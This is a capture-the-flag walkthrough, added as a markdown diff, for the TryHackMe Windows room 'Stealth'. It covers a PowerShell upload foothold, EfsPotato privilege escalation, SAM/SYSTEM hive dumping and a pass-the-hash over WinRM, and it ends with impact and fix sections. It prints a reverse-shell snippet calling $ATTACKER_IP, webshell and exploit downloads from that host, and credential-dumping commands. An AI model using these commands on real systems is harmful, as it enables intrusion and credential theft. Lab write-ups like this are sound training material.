@@ -1,0 +1,194 @@
+---
+title: 'Stealth'
+description: 'A PowerShell Script Analyser web app runs any uploaded .ps1 for a foothold; a webshell dropped in the Apache webroot runs with SeImpersonatePrivilege, so EfsPotato dumps the SAM/SYSTEM hives and a pass-the-hash lands Administrator.'
+date: 2026-08-01
+platform: tryhackme
+room: 'Stealth'
+roomUrl: 'https://tryhackme.com/room/stealth'
+difficulty: medium
+tags:
+  - 'web'
+  - 'file-upload'
+  - 'rce'
+  - 'windows'
+  - 'pass-the-hash'
+  - 'privesc'
+  - 'php'
+vulnClasses:
+  - 'unrestricted file upload'
+  - 'security patch bypass'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Stealth — A PowerShell Upload Foothold, EfsPotato, and a Pass-the-Hash to Administrator**
+
+_A walkthrough of the Windows boot2root "Stealth" on TryHackMe. A "PowerShell Script Analyser" web app on 8080/8443 runs whatever_ _`.ps1`_ _you upload, so a reverse-shell script gives a foothold as_ _`evader`\*\*. Code executing inside the Apache service context carries_ _`SeImpersonatePrivilege`\*\*, so we drop a webshell, compile_ **_EfsPotato_** _(a CVE-2021-36942 patch bypass) on-box with the .NET compiler, and use it to run a SAM/SYSTEM registry backup as SYSTEM. secretsdump recovers the Administrator NTLM hash, and a pass-the-hash over WinRM finishes the box._
+
+> Flags and hashes are redacted. The attacker IP is shown as `$ATTACKER_IP` and target log octets as `10.x.x.x`. Stealth is authorized training on TryHackMe; everything here was performed against that sanctioned target.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Ports 8080/8443 serve a **PowerShell Script Analyser** (Apache + PHP, XAMPP) that **executes any** **`.ps1`** **you upload**. We upload a PowerShell reverse shell → foothold as **evader** (medium integrity). The user flag hides behind a base64 blob (`encodedflag`) pointing at a hidden `.php` on port 8000 that only renders after we delete its `log.txt` → **user.txt**. `PrivescCheck` flags the Apache2.4 service, and code running inside the Apache service context holds **`SeImpersonatePrivilege`** — so from a dropped **p0wny webshell** we compile **EfsPotato** (`exploit.cs`, a **CVE-2021-36942 patch bypass**) and a `backup.cs` helper with `csc.exe`, then run `exploit.exe backup.exe` to execute **`reg save HKLM\SAM`** **/** **`HKLM\SYSTEM`** **as SYSTEM**. We pull the hives over the web port, run **`impacket-secretsdump`** to recover the **Administrator NTLM hash**, and **evil-winrm pass-the-hash** → **root.txt**.
+
+</Callout>
+
+### **The target**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-tun0-ip>
+```
+
+```text
+PORT     STATE SERVICE        VERSION
+139/tcp  open  netbios-ssn    Microsoft Windows netbios-ssn
+445/tcp  open  microsoft-ds
+3389/tcp open  ms-wbt-server  Microsoft Terminal Services   # host: HostEvasion
+5985/tcp open  http           Microsoft HTTPAPI httpd 2.0    # WinRM
+8000/tcp open  http           PHP cli server
+8080/tcp open  http           Apache httpd 2.4.56 (Win64) PHP/8.0.28   # PowerShell Script Analyser
+8443/tcp open  ssl/http       Apache httpd 2.4.56 (Win64) PHP/8.0.28
+```
+
+The "PowerShell Script Analyser" on 8080/8443 is the entry point; 8000 is a separate PHP server that serves the user flag page; WinRM (5985) is the privesc exit.
+
+### **Step 1 — Upload a PowerShell reverse shell (foothold as evader)**
+
+The app accepts a PowerShell script and runs it. We upload a `.ps1` that connects back to us:
+
+```text
+# revshell.ps1 (abbreviated) — connects to the listener and pipes a shell
+$TCPClient = New-Object Net.Sockets.TCPClient('$ATTACKER_IP', 4444)
+$NetworkStream = $TCPClient.GetStream()
+...
+```
+
+Upload it, wait a few seconds for the analyser to run it, and catch the shell:
+
+```text
+nc -lvnp 4444
+# connect from 10.x.x.x
+SHELL> whoami
+# hostevasion\evader
+```
+
+<Callout type="insight">
+
+The app does exactly what its name says — it **runs the script you give it**. There is no analysis sandbox: "upload a PowerShell script to be analysed" is unrestricted code execution with the web server's privileges.
+
+</Callout>
+
+### **Step 2 — Recover the user flag**
+
+evader's Desktop holds an `encodedflag` — a base64 blob wrapped as a fake certificate:
+
+```text
+SHELL> more C:\Users\evader\Desktop\encodedflag
+-----BEGIN CERTIFICATE-----
+<base64>
+-----END CERTIFICATE-----
+
+echo '<base64>' | base64 -d
+# You can get the flag by visiting the link http://<IP_OF_THIS_PC>:8000/asdasdadasdjakjdnsdfsdfs.php
+```
+
+That page only renders the flag once we clear the stale log it checks for, under the XAMPP webroot:
+
+```text
+SHELL> cd C:\xampp\htdocs\uploads
+SHELL> del log.txt
+# refresh http://$IP:8000/asdasdadasdjakjdnsdfsdfs.php -> THM{<redacted>}
+```
+
+### **Step 3 — Enumerate: Apache service + SeImpersonate**
+
+The interactive shell has only `SeChangeNotifyPrivilege` — nothing abusable. We upload and run **PrivescCheck**:
+
+```text
+powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck"
+# Services - Image File Permissions:
+#   Name: Apache2.4   User: .\evader   ModifiablePath: C:\xampp\apache\bin\httpd.exe
+#   Status: Vulnerable - Severity: High
+```
+
+The web server runs as a service, and code executing inside that Apache service context holds `SeImpersonatePrivilege` — the precondition for a "potato" attack. So we drop a PHP webshell into the webroot and drive the privesc from there:
+
+```text
+curl http://$ATTACKER_IP/p0wny-shell.php -o p0wny-shell.php
+# browse to http://$IP:8080/p0wny-shell.php
+```
+
+### **Step 4 — EfsPotato → SAM/SYSTEM backup as SYSTEM**
+
+The box ships the .NET Framework compiler, so we compile the exploit on-target. `exploit.cs` is **EfsPotato** (EfsRpcEncryptFileSrv, a CVE-2021-36942 patch bypass); `backup.cs` simply shells out to `reg save` for the SAM and SYSTEM hives:
+
+```text
+// backup.cs (core)
+ExecuteCommand("reg.exe", "save HKLM\\SYSTEM C:\\xampp\\htdocs\\system.bak");
+ExecuteCommand("reg.exe", "save HKLM\\SAM C:\\xampp\\htdocs\\sam.bak");
+```
+
+Compile both with the framework's `csc.exe`, then let EfsPotato run the backup helper as SYSTEM:
+
+```text
+SHELL> curl http://$ATTACKER_IP/backup.cs  -o backup.cs
+SHELL> curl http://$ATTACKER_IP/exploit.cs -o exploit.cs
+SHELL> C:\Windows\Microsoft.NET\Framework\v4.0.30319\csc.exe exploit.cs -nowarn:1691,618
+SHELL> C:\Windows\Microsoft.NET\Framework\v4.0.30319\csc.exe backup.cs
+SHELL> exploit.exe backup.exe
+# [+] Current user: HOSTEVASION\evader
+# [+] Pipe: \pipe\lsarpc  ... process created
+# Backup completed successfully.
+```
+
+### **Step 5 — secretsdump → pass-the-hash → root.txt**
+
+The hives land in the webroot, so we pull them over the Apache port and extract the local hashes:
+
+```text
+wget http://$IP:8080/sam.bak
+wget http://$IP:8080/system.bak
+impacket-secretsdump -sam sam.bak -system system.bak local
+# Administrator:500:...:<redacted>:::
+```
+
+Then pass the Administrator hash straight to WinRM — no cracking needed:
+
+```text
+evil-winrm -i $IP -u Administrator -H <redacted>
+# *Evil-WinRM* PS C:\Users\Administrator\Desktop> cat flag.txt
+# THM{<redacted>}
+```
+
+### **Impact**
+
+<Callout type="critical">
+
+**Critical — unauthenticated to Administrator (CVSS 3.1 \~9.8,** **`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`\*\***).\*\* A web app that executes uploaded PowerShell is unauthenticated remote code execution; the resulting service-context code holds `SeImpersonatePrivilege`, and EfsPotato (an unpatched impersonation bypass) turns that into SYSTEM-level execution. Dumping the SAM/SYSTEM hives yields the local Administrator NTLM hash, which is reusable over WinRM via pass-the-hash — no password ever needs cracking.
+
+</Callout>
+
+### **Recommended fix**
+
+<Callout type="fix">
+
+1. **Never execute uploaded scripts.** If the app must analyse PowerShell, parse it statically in a locked-down sandbox with no network and no shell — and require authentication to upload at all.
+2. **Patch the host** so EfsPotato / CVE-2021-36942-class impersonation bypasses no longer work, and remove `SeImpersonatePrivilege` from service accounts that do not need it.
+3. **Don't run the web server as a privileged local service**; use a least-privilege service account with no impersonation rights.
+4. **Keep the SAM/SYSTEM hives protected** — restrict `reg save` and monitor for hive exports to web-served directories.
+
+</Callout>
+
+### **Takeaways**
+
+- **"Analyse this script" often means "run this script."** An upload that executes is RCE, full stop.
+- **Service context carries the keys.** A shell that looks unprivileged can still hold `SeImpersonatePrivilege` when it runs inside a service — always check where your code is executing, not just `whoami /priv` in the first shell.
+- **Potatoes are still on the menu.** On unpatched hosts, EfsPotato turns `SeImpersonatePrivilege` into SYSTEM in one step.
+- **Dump, don't crack.** SAM/SYSTEM → secretsdump → pass-the-hash reaches Administrator without ever knowing the password.
+
+Thanks for reading. Stealth is a tidy chain from a careless "analyser" upload to full Administrator — a reminder that executing user input, and leaving impersonation rights on a service, are each a direct road to SYSTEM.
